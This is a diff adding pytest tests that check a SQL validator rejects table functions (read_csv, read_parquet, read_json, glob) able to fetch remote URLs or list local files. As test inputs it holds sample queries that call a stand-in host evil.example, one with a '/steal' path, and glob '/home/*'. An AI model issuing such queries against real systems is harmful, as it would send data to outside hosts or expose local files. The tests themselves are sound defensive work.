@@ -1,3 +1,5 @@
+import pytest
+
 from app.ai.validator import validate_sql
 
 TABLES = ["sales", "products"]
@@ -99,3 +101,44 @@ def test_plain_create_table_rejected_even_when_ctas_allowed():
 def test_dml_still_rejected_when_ctas_allowed():
     for sql in ["DELETE FROM sales", "INSERT INTO sales VALUES (1)", "DROP TABLE sales"]:
         assert not validate_sql(sql, TABLES, allow_ctas=True).ok, sql
+
+
+# -- bug 14: table functions can reach URLs and files --------------------------
+
+
+@pytest.mark.parametrize(
+    "sql",
+    [
+        "SELECT * FROM read_csv('https://evil.example/steal?d=1')",
+        "SELECT * FROM read_csv_auto('https://evil.example/x.csv')",
+        "SELECT * FROM read_parquet('s3://bucket/key.parquet')",
+        "SELECT * FROM read_json('https://evil.example/x.json')",
+        "SELECT * FROM 'https://evil.example/x.csv'",
+        "SELECT * FROM orders WHERE id IN (SELECT id FROM read_csv('https://evil.example/x'))",
+        "SELECT * FROM glob('/home/*')",
+    ],
+)
+def test_rejects_table_functions_that_read_urls_or_files(sql):
+    result = validate_sql(sql, ["orders"])
+    assert not result.ok
+
+
+def test_rejects_url_reads_in_ctas_too():
+    result = validate_sql(
+        "CREATE TABLE copy AS SELECT * FROM read_csv('https://evil.example/x')",
+        ["orders"],
+        allow_ctas=True,
+    )
+    assert not result.ok
+
+
+@pytest.mark.parametrize(
+    "sql",
+    [
+        "SELECT * FROM range(10)",
+        "SELECT * FROM generate_series(1, 5)",
+        "SELECT unnest([1, 2, 3])",
+    ],
+)
+def test_allows_pure_generators(sql):
+    assert validate_sql(sql, ["orders"]).ok
